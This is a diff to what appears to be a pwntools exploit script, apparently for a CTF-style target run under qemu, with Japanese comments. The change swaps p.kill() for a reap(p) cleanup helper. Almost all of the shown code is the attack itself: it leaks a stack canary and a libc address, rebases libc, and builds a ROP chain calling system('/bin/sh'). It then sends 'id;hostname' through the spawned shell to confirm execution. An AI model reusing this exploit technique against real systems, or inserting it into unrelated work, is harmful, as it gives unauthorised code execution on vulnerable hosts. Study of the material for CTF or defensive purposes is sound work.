@@ -59,22 +59,22 @@ def attempt(libc):
         canary = int(canary_s, 16)
         libc_ret = int(libcret_s, 16)
     except Exception:
-        p.kill(); os.close(m); return None, "leak parse"
+        reap(p); os.close(m); return None, "leak parse"
     if canary & 0xFF != 0:            # canary の LSB は 00
-        p.kill(); os.close(m); return None, "leak sanity"
+        reap(p); os.close(m); return None, "leak sanity"
 
     libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
     if libc_addr is None:
-        p.kill(); os.close(m); return None, "no libc base"
+        reap(p); os.close(m); return None, "no libc base"
     # リークした戻り先が libc の内側にあること。以前は `libc_ret >> 40 == 0x7FFF` で
     # 判定していたが、0x7fff... でも 0x7f になるので**決して真にならない**死んだ検査だった
     # （スタックも libc も 0x7f 帯なので、上位バイトでは区別できない）。
     if not (0 <= libc_ret - libc_addr < 0x400000):
-        p.kill(); os.close(m); return None, "leak outside libc"
+        reap(p); os.close(m); return None, "leak outside libc"
 
     libc.address = libc_addr
     if libc.address & 0xFFF:
-        p.kill(); os.close(m); return None, "base unaligned"
+        reap(p); os.close(m); return None, "base unaligned"
 
     rop = ROP(libc)
     pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
@@ -90,7 +90,7 @@ def attempt(libc):
         p64(pop_rdi), p64(binsh), p64(ret), p64(system),  # system("/bin/sh")
     )
     if any(b in BAD for b in payload):
-        p.kill(); os.close(m); return None, "badchars(retry)"
+        reap(p); os.close(m); return None, "badchars(retry)"
 
     os.write(m, payload + b"\n")   # トークン投入(scanf=1, printf は canary LSB=00 で停止)
     time.sleep(0.15)
@@ -102,7 +102,7 @@ def attempt(libc):
     os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(5)}${{IFS}}OK\n".encode())
     time.sleep(0.4)
     out = read_for(m, 0.6)
-    p.kill(); os.close(m)
+    reap(p); os.close(m)
 
     if f"{stage_marker(5)} OK".encode() in out or b"uid=" in out:
         return (libc.address, canary, out), None
